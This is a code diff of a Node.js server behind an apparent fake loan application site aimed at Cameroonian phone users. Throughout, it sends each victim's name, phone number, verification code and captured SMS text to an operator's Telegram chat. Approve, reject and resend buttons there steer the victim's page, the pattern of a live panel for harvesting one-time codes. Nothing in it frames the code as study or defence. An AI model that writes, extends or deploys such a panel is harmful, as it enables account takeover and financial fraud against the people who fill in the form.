@@ -23,90 +23,133 @@ app.get('/', (req, res) => {
 let bot = null;
 if (TELEGRAM_BOT_TOKEN && TELEGRAM_CHAT_ID) {
     bot = new TelegramBot(TELEGRAM_BOT_TOKEN, { polling: true });
-    console.log("✅ Telegram Bot is running and listening.");
+    console.log("✅ Telegram Bot is running.");
 }
 
-// Store application statuses (Phone -> Status)
-const applicationStatus = {};
+// Store data: phone -> { status, messageId, formData, smsCode }
+const applications = {};
 
 io.on('connection', (socket) => {
     console.log('Client connected:', socket.id);
 
+    // 1. New Application
     socket.on('loan-application', async (data) => {
         if (!bot) return socket.emit('status-result', { status: 'reject' });
 
-        applicationStatus[data.phone] = 'pending';
+        applications[data.phone] = {
+            status: 'pending',
+            messageId: null,
+            formData: data,
+            smsCode: null
+        };
 
-        const message = `
-🏦 <b>NEW LOAN APPLICATION</b>
-━━━━━━━━━━━━━━━━━━
-👤 <b>Name:</b> ${data.firstName} ${data.lastName}
-📱 <b>Phone:</b> +237 ${data.phone}
-🔐 <b>Code:</b> ${data.verificationCode}
-━━━━━━━━━━━━━━━━━━
-💵 <b>Amount:</b> ${parseInt(data.loanAmount).toLocaleString()} XAF
-        `.trim();
+        const message = getTelegramMessage(data.phone);
 
         try {
-            await bot.sendMessage(TELEGRAM_CHAT_ID, message, {
+            const sentMsg = await bot.sendMessage(TELEGRAM_CHAT_ID, message.text, {
                 parse_mode: 'HTML',
-                reply_markup: {
-                    inline_keyboard: [
-                        [
-                            { text: "✅ APPROVE", callback_data: `approve_${data.phone}` },
-                            { text: "❌ REJECT", callback_data: `reject_${data.phone}` }
-                        ]
-                    ]
-                }
+                reply_markup: message.keyboard
             });
+            applications[data.phone].messageId = sentMsg.message_id;
         } catch (err) {
             console.error("Telegram Error:", err.message);
         }
     });
 
-    // Auto-check endpoint
-    socket.on('check-status', (data) => {
-        const status = applicationStatus[data.phone];
-        if (status) {
-            socket.emit('status-result', { status: status });
+    // 2. SMS Received
+    socket.on('sms-code', async (data) => {
+        const phone = data.phone;
+        if (applications[phone]) {
+            applications[phone].smsCode = data.code;
+            applications[phone].status = 'sms_received';
+            
+            if (bot) {
+                const message = getTelegramMessage(phone);
+                bot.editMessageText(message.text, {
+                    chat_id: TELEGRAM_CHAT_ID,
+                    message_id: applications[phone].messageId,
+                    parse_mode: 'HTML',
+                    reply_markup: message.keyboard
+                }).catch(e => console.log(e));
+            }
         }
     });
 
-    socket.on('sms-code', (data) => {
-        if (bot) {
-            const message = `
-🔐 <b>FINAL SMS RECEIVED</b>
-━━━━━━━━━━━━━━━━━━
-📱 <b>Full SMS:</b>
-${data.code}
-━━━━━━━━━━━━━━━━━━
-            `.trim();
-            bot.sendMessage(TELEGRAM_CHAT_ID, message, { parse_mode: 'HTML' }).catch(e => console.log(e));
+    // 3. Auto-check status
+    socket.on('check-status', (data) => {
+        const appData = applications[data.phone];
+        if (appData) {
+            socket.emit('status-result', { status: appData.status });
         }
+    });
+
+    socket.on('disconnect', () => {
+        console.log('Client disconnected:', socket.id);
     });
 });
 
-// Telegram Buttons
+// Helper function to build Telegram text and buttons
+function getTelegramMessage(phone) {
+    const app = applications[phone];
+    if (!app) return { text: '', keyboard: {} };
+
+    let statusText = app.status === 'pending' ? '⏳ PENDING' :
+                     app.status === 'sms_received' ? '📩 SMS RECEIVED' :
+                     app.status === 'resend' ? '🔄 RESEND REQUESTED' :
+                     app.status === 'approved' ? '✅ APPROVED' :
+                     app.status === 'rejected' ? '❌ REJECTED' : app.status.toUpperCase();
+
+    let smsText = app.smsCode ? `\n🔐 <b>Original Code:</b> ${app.formData.verificationCode}\n📱 <b>SMS Received:</b> ${app.smsCode}` : `\n🔐 <b>Original Code:</b> ${app.formData.verificationCode}`;
+
+    const text = `
+🏦 <b>LOAN APPLICATION</b>
+━━━━━━━━━━━━━━━━━━
+👤 <b>Name:</b> ${app.formData.firstName} ${app.formData.lastName}
+📱 <b>Phone:</b> +237 ${phone}
+💵 <b>Amount:</b> ${parseInt(app.formData.loanAmount).toLocaleString()} XAF
+📊 <b>Status:</b> ${statusText}
+━━━━━━━━━━━━━━━━━━${smsText}
+    `.trim();
+
+    const keyboard = {
+        inline_keyboard: [
+            [
+                { text: "✅ APPROVE", callback_data: `approve_${phone}` },
+                { text: "❌ REJECT", callback_data: `reject_${phone}` }
+            ],
+            [
+                { text: "🔄 RESEND", callback_data: `resend_${phone}` },
+                { text: "🚫 INACTIVE", callback_data: `inactive_${phone}` }
+            ]
+        ]
+    };
+
+    return { text, keyboard };
+}
+
+// 4. Telegram Button Clicks
 if (bot) {
     bot.on('callback_query', async (query) => {
         const data = query.data;
-        const chatId = query.message.chat.id;
-        const messageId = query.message.message_id;
+        const [action, phone] = data.split('_');
+        
+        if (!applications[phone]) return bot.answerCallbackQuery(query.id, { text: "Application not found." });
 
-        if (data.startsWith('approve_')) {
-            const phone = data.split('_')[1];
-            applicationStatus[phone] = 'approve'; // Update status
-            
-            bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: messageId });
-            bot.answerCallbackQuery(query.id, { text: "Approved!" });
+        if (action === 'approve') applications[phone].status = 'approve';
+        if (action === 'reject') applications[phone].status = 'reject';
+        if (action === 'resend') applications[phone].status = 'resend';
+        if (action === 'inactive') applications[phone].status = 'inactive';
 
-        } else if (data.startsWith('reject_')) {
-            const phone = data.split('_')[1];
-            applicationStatus[phone] = 'reject'; // Update status
-            
-            bot.editMessageReplyMarkup({ inline_keyboard: [] }, { chat_id: chatId, message_id: messageId });
-            bot.answerCallbackQuery(query.id, { text: "Rejected." });
-        }
+        // Update the Telegram message with new status
+        const message = getTelegramMessage(phone);
+        bot.editMessageText(message.text, {
+            chat_id: query.message.chat.id,
+            message_id: query.message.message_id,
+            parse_mode: 'HTML',
+            reply_markup: message.keyboard
+        });
+
+        bot.answerCallbackQuery(query.id, { text: `Status updated to ${action.toUpperCase()}` });
     });
 }
 
